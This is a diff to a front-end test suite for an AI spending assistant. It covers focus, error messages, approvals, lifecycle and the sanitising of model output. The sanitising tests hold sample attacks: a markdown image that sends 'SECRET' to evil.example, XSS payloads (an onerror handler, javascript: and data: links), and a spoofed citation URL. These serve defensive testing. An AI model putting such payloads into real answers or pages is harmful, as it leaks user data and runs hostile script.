@@ -13,6 +13,7 @@ import userEvent from '@testing-library/user-event'
 import { App } from '../../App'
 import { createChat } from '../../assistant'
 import { createStore, searchTransactions } from '../../data'
+import { AccountInUseError, errorLine } from '../../zs'
 import type { AppAccount, AssistantModel, ToolAnswer } from '../../zs'
 import type { askWithTools } from '../../zs'
 import { clearHighlights, isHighlighted } from '../highlight'
@@ -125,6 +126,17 @@ async function ask(user: ReturnType<typeof userEvent.setup>, q: string) {
   await user.type(question(), `${q}{Enter}`)
 }
 
+/** jsdom has no matchMedia: this one says the screen is narrow. */
+function narrowScreen() {
+  window.matchMedia = (query: string) =>
+    ({
+      matches: query.includes('max-width'),
+      media: query,
+      addEventListener: () => {},
+      removeEventListener: () => {},
+    }) as unknown as MediaQueryList
+}
+
 afterEach(() => {
   clearHighlights()
   // @ts-expect-error jsdom has no matchMedia; one test adds it.
@@ -166,13 +178,16 @@ describe('connecting', () => {
     expect(deps.openConnect).toHaveBeenCalledWith({
       appName: 'Spending',
       cap: 2_500_000n,
+      signal: expect.any(AbortSignal),
     })
     expect(screen.getByRole('status')).toHaveTextContent(
       'Waiting for ZeroSignal…',
     )
-    expect(
-      screen.getByRole('button', { name: 'Connect ZeroSignal' }),
-    ).toBeDisabled()
+    const button = screen.getByRole('button', { name: 'Connect ZeroSignal' })
+    expect(button).toHaveAttribute('aria-disabled', 'true')
+    // A second press while the window is open opens no second window.
+    fireEvent.click(button)
+    expect(deps.openConnect).toHaveBeenCalledTimes(1)
   })
 
   it.each([
@@ -200,7 +215,7 @@ describe('connecting', () => {
     )
     expect(
       screen.getByRole('button', { name: 'Connect ZeroSignal' }),
-    ).toBeEnabled()
+    ).toHaveAttribute('aria-disabled', 'false')
   })
 
   it('reports a failed connect', async () => {
@@ -232,6 +247,16 @@ describe('connecting', () => {
     ).toBeInTheDocument()
   })
 
+  it('puts focus in the question box once connected', async () => {
+    const { user } = setup({
+      loadAccount: vi.fn(() => null),
+      openConnect: vi.fn(async () => approved()),
+    })
+    await user.click(screen.getByRole('button', { name: 'Connect ZeroSignal' }))
+    await ready()
+    await waitFor(() => expect(question()).toHaveFocus())
+  })
+
   it('warns when the browser would not keep the key', async () => {
     setup({
       loadAccount: vi.fn(() => null),
@@ -257,10 +282,22 @@ describe('starting', () => {
     expect(
       await screen.findByText('The assistant couldn’t start'),
     ).toBeInTheDocument()
-    expect(screen.getByText('Could not start: offline')).toBeInTheDocument()
+    expect(
+      screen.getByText('Something went wrong. Try again in a moment.'),
+    ).toBeInTheDocument()
     await user.click(screen.getByRole('button', { name: 'Try again' }))
     await ready()
     expect(deps.startClient).toHaveBeenCalledTimes(2)
+  })
+
+  it('says when another tab runs the assistant, and offers Try again', async () => {
+    const err = new AccountInUseError()
+    setup({ startClient: vi.fn(async () => Promise.reject(err)) })
+    const alert = await screen.findByRole('alert')
+    expect(alert).toHaveTextContent(errorLine(err))
+    expect(
+      within(alert).getByRole('button', { name: 'Try again' }),
+    ).toBeInTheDocument()
   })
 
   it('says so plainly when no model can be used', async () => {
@@ -308,19 +345,18 @@ describe('a conversation', () => {
         status: 'looking-up',
         text: '',
         activity: [
-          { id: '1', kind: 'tool', label: 'duplicate charges', state: 'done' },
+          { id: '1', kind: 'tool', label: 'Duplicate charges', state: 'done' },
           {
             id: '2',
             kind: 'web',
-            label: 'doordash double charge',
+            label: 'Searched the web for “doordash double charge”',
             state: 'failed',
           },
           {
             id: '3',
             kind: 'web',
-            label: 'help.doordash.com',
+            label: 'Searching the web',
             state: 'running',
-            url: 'https://help.doordash.com/x',
           },
         ],
       }),
@@ -328,13 +364,12 @@ describe('a conversation', () => {
     expect(screen.getByText('Looking things up…')).toBeInTheDocument()
     const lookups = screen.getByRole('list', { name: 'Lookups' })
     const items = within(lookups).getAllByRole('listitem')
-    expect(items[0]).toHaveTextContent('duplicate charges done')
-    expect(items[1]).toHaveTextContent('doordash double charge failed')
-    expect(within(items[2]).getByRole('link')).toHaveAttribute(
-      'href',
-      'https://help.doordash.com/x',
+    expect(items[0]).toHaveTextContent(/^Duplicate charges done$/)
+    expect(items[1]).toHaveTextContent(
+      /^Searched the web for “doordash double charge” failed$/,
     )
-    expect(items[2]).toHaveTextContent('running')
+    expect(items[2]).toHaveTextContent(/^Searching the web running$/)
+    expect(within(lookups).queryByRole('link')).toBeNull()
   })
 
   it('renders a finished answer with its sources and what it cost', async () => {
@@ -349,8 +384,13 @@ describe('a conversation', () => {
             { url: 'https://help.netflix.com/plans', title: 'Netflix plans' },
           ],
           activity: [
-            { id: '1', kind: 'tool', label: 'subscriptions', state: 'done' },
-            { id: '2', kind: 'web', label: 'netflix price', state: 'done' },
+            { id: '1', kind: 'tool', label: 'Subscriptions', state: 'done' },
+            {
+              id: '2',
+              kind: 'web',
+              label: 'Searched the web for “netflix price”',
+              state: 'done',
+            },
           ],
         }),
       ),
@@ -373,6 +413,66 @@ describe('a conversation', () => {
     expect(screen.getByRole('list', { name: 'Lookups' })).toHaveTextContent(
       'netflix price',
     )
+  })
+
+  async function answered(text: string, over: Partial<ToolAnswer> = {}) {
+    const { user, calls } = setup()
+    await ready()
+    await ask(user, 'Hi')
+    await act(async () => calls[0].resolve(answer({ text, ...over })))
+    return document.querySelector('.answer-text')!
+  }
+
+  it('loads no image the model writes, and shows its words', async () => {
+    const text = await answered(
+      'Look: ![your spending](https://evil.example/p.png?d=SECRET) done',
+    )
+    expect(text.querySelector('img')).toBeNull()
+    expect(text).toHaveTextContent('Look: your spending done')
+    expect(text.innerHTML).not.toContain('evil.example')
+  })
+
+  it('drops raw HTML, an image with a handler included', async () => {
+    const text = await answered(
+      'Hi <img src=x onerror="alert(1)"> there\n\n<img src="https://evil.example/a.png">',
+    )
+    expect(text.querySelector('img')).toBeNull()
+    expect(text.innerHTML).not.toContain('onerror')
+  })
+
+  it.each([
+    ['javascript:', '[click me](javascript:alert(1))'],
+    ['data:', '[click me](data:text/html,<script>alert(1)</script>)'],
+    ['relative', '[click me](/settings)'],
+    ['mailto:', '[click me](mailto:someone@example.com)'],
+  ])('makes a %s link plain text', async (_kind, markdown) => {
+    const text = await answered(`Go ${markdown} now`)
+    expect(text.querySelector('a')).toBeNull()
+    expect(text).toHaveTextContent('Go click me now')
+  })
+
+  it('a citation links to its source, whatever URL the model wrote', async () => {
+    // A link with a title is not one `numberSources` renumbers, so the
+    // model's own URL reaches the page beside a real source's number.
+    const text = await answered(
+      'Netflix went up[1](https://help.netflix.com/plans), says[¹](https://evil.example/x "Netflix"), and[²](https://other.example/y "t").',
+      {
+        citations: [
+          { url: 'https://help.netflix.com/plans', title: 'Netflix plans' },
+        ],
+      },
+    )
+    const cites = within(text as HTMLElement).getAllByRole('link', {
+      name: 'Source 1: Netflix plans',
+    })
+    expect(cites).toHaveLength(2)
+    for (const cite of cites) {
+      expect(cite).toHaveAttribute('href', 'https://help.netflix.com/plans')
+    }
+    expect(text.innerHTML).not.toContain('evil.example')
+    // A number no source has is an ordinary link to where it says.
+    const other = within(text as HTMLElement).getByRole('link', { name: '²' })
+    expect(other).toHaveAttribute('href', 'https://other.example/y')
   })
 
   it('says when the cost isn’t known, and shows a problem', async () => {
@@ -417,6 +517,7 @@ describe('a conversation', () => {
     await user.click(screen.getByRole('button', { name: 'New chat' }))
     expect(await ready()).toBeInTheDocument()
     expect(screen.queryByText('Hi', { selector: '.question' })).toBeNull()
+    await waitFor(() => expect(question()).toHaveFocus())
   })
 
   it('reads the model, web search and month on screen when a question is sent', async () => {
@@ -491,7 +592,7 @@ describe('approvals', () => {
     expect(card).toHaveTextContent('now Uncategorised')
     expect(
       screen.getByText(
-        'Approval needed: File 7 transactions under Shopping. Approve or decline below.',
+        'Approval needed: File 7 transactions under Shopping. Approve or decline it in the assistant.',
       ),
     ).toBeInTheDocument()
 
@@ -502,6 +603,52 @@ describe('approvals', () => {
     expect(filed.map((t) => t.category)).toEqual(ids.map(() => 'Shopping'))
     expect(isHighlighted(ids[0])).toBe(true)
     expect(isHighlighted('category:Shopping')).toBe(true)
+  })
+
+  it('focus goes to the question box after Approve, not to the page', async () => {
+    const { user, tool, calls } = await running()
+    let done!: Promise<string>
+    act(() => {
+      done = tool('set_budget').run(
+        { category: 'Dining', monthly_amount: 300 },
+        calls[0].opts.signal,
+      )
+    })
+    await user.click(screen.getByRole('button', { name: 'Approve' }))
+    await done
+    expect(screen.queryByRole('button', { name: 'Approve' })).toBeNull()
+    await waitFor(() => expect(question()).toHaveFocus())
+  })
+
+  it('a reset ends the conversation, and the card with it', async () => {
+    const { store, user, tool, calls } = await running()
+    const ids = store
+      .get()
+      .transactions.slice(0, 2)
+      .map((t) => t.id)
+    let done!: Promise<string>
+    act(() => {
+      done = tool('set_category').run(
+        { transaction_ids: ids, category: 'Other' },
+        calls[0].opts.signal,
+      )
+    })
+    const settled = done.then(
+      () => 'answered',
+      () => 'aborted',
+    )
+    expect(screen.getByRole('button', { name: 'Approve' })).toBeInTheDocument()
+    await user.click(screen.getByRole('button', { name: 'More' }))
+    await user.click(screen.getByRole('button', { name: 'Reset sample data…' }))
+    await user.click(screen.getByRole('button', { name: 'Reset' }))
+    expect(calls[0].opts.signal?.aborted).toBe(true)
+    expect(await settled).toBe('aborted')
+    expect(screen.queryByRole('button', { name: 'Approve' })).toBeNull()
+    expect(
+      screen.queryByText('Sort out my uncategorised transactions', {
+        selector: '.question',
+      }),
+    ).toBeNull()
   })
 
   it('declining changes nothing', async () => {
@@ -541,13 +688,7 @@ describe('approvals', () => {
   })
 
   it('the closed sheet’s button shows that an approval is waiting', async () => {
-    window.matchMedia = (query: string) =>
-      ({
-        matches: query.includes('max-width'),
-        media: query,
-        addEventListener: () => {},
-        removeEventListener: () => {},
-      }) as unknown as MediaQueryList
+    narrowScreen()
     const { calls, user, store } = setup()
     const toggle = screen.getByRole('button', { name: /^Assistant/ })
     await user.click(toggle)
@@ -567,6 +708,30 @@ describe('approvals', () => {
       'Assistant 1 change waiting for your approval',
     )
     expect(toggle).toHaveClass('has-attention')
+    // The closed sheet is inert, so what a screen reader is told sits
+    // outside it, and says where to go.
+    const live = screen.getByText(/^Approval needed:/)
+    expect(live).toHaveAttribute('aria-live', 'assertive')
+    expect(live.closest('[inert]')).toBeNull()
+    expect(live).toHaveTextContent(
+      'Approval needed: File 1 transaction under Other. Open the assistant to approve or decline it.',
+    )
+  })
+
+  it('Escape in the model list does not close the sheet', async () => {
+    narrowScreen()
+    const { user } = setup()
+    await user.click(screen.getByRole('button', { name: /^Assistant/ }))
+    await ready()
+    const select = screen.getByRole('combobox', { name: /^Model/ })
+    select.focus()
+    await user.keyboard('{Escape}')
+    expect(
+      screen.getByRole('dialog', { name: 'Assistant' }),
+    ).toBeInTheDocument()
+    question().focus()
+    await user.keyboard('{Escape}')
+    expect(screen.queryByRole('dialog', { name: 'Assistant' })).toBeNull()
   })
 })
 
@@ -608,6 +773,37 @@ describe('the account chip', () => {
     expect(screen.queryByText(/Set the balance you want/)).toBeNull()
   })
 
+  it('Add money opens ZeroSignal inside the click too', async () => {
+    const { user, deps } = setup()
+    await ready()
+    await user.click(
+      screen.getByRole('button', { name: 'App account, balance $4.21' }),
+    )
+    await user.click(screen.getByRole('button', { name: 'Add money' }))
+    fireEvent.change(screen.getByRole('textbox', { name: 'Balance to have' }), {
+      target: { value: '3' },
+    })
+    fireEvent.click(screen.getByRole('button', { name: 'Add money' }))
+    expect(deps.openConnect).toHaveBeenCalledTimes(1)
+    expect(deps.openConnect).toHaveBeenCalledWith({
+      appName: 'Spending',
+      cap: 3_000_000n,
+      signal: expect.any(AbortSignal),
+    })
+  })
+
+  it('Cancel on the form puts focus back in the question box', async () => {
+    const { user } = setup()
+    await ready()
+    await user.click(
+      screen.getByRole('button', { name: 'App account, balance $4.21' }),
+    )
+    await user.click(screen.getByRole('button', { name: 'Add money' }))
+    await user.click(screen.getByRole('button', { name: 'Cancel' }))
+    expect(screen.queryByRole('button', { name: 'Cancel' })).toBeNull()
+    await waitFor(() => expect(question()).toHaveFocus())
+  })
+
   it('a new account restarts the session', async () => {
     const { user, deps } = setup({
       openConnect: vi.fn(async () => approved('NEWADDRESS234567890')),
@@ -644,7 +840,7 @@ describe('the account chip', () => {
     ).toBeInTheDocument()
     expect(deps.forgetAccount).toHaveBeenCalled()
     expect(deps.stopClient).toHaveBeenCalled()
-    expect(screen.getByRole('button', { name: 'Connect' })).toBeInTheDocument()
+    expect(screen.getByRole('button', { name: 'Connect' })).toHaveFocus()
   })
 
   it('Connect, with no account, brings the form into view', async () => {
@@ -662,10 +858,28 @@ describe('the account chip', () => {
 })
 
 describe('lifecycle', () => {
-  it('closes the client when the page is hidden', async () => {
+  it('closes the client when the page unloads', async () => {
     const { client } = setup()
     await ready()
-    window.dispatchEvent(new Event('pagehide'))
+    window.dispatchEvent(
+      new PageTransitionEvent('pagehide', { persisted: false }),
+    )
     expect(client.close).toHaveBeenCalled()
+  })
+
+  it('keeps the client of a page kept for Back, and answers after it', async () => {
+    const { client, deps, calls, user } = setup()
+    await ready()
+    window.dispatchEvent(
+      new PageTransitionEvent('pagehide', { persisted: true }),
+    )
+    window.dispatchEvent(
+      new PageTransitionEvent('pageshow', { persisted: true }),
+    )
+    expect(client.close).not.toHaveBeenCalled()
+    expect(deps.stopClient).not.toHaveBeenCalled()
+    await ask(user, 'Hi')
+    expect(calls).toHaveLength(1)
+    expect(vi.mocked(deps.createChat).mock.calls[0][0].client).toBe(client)
   })
 })
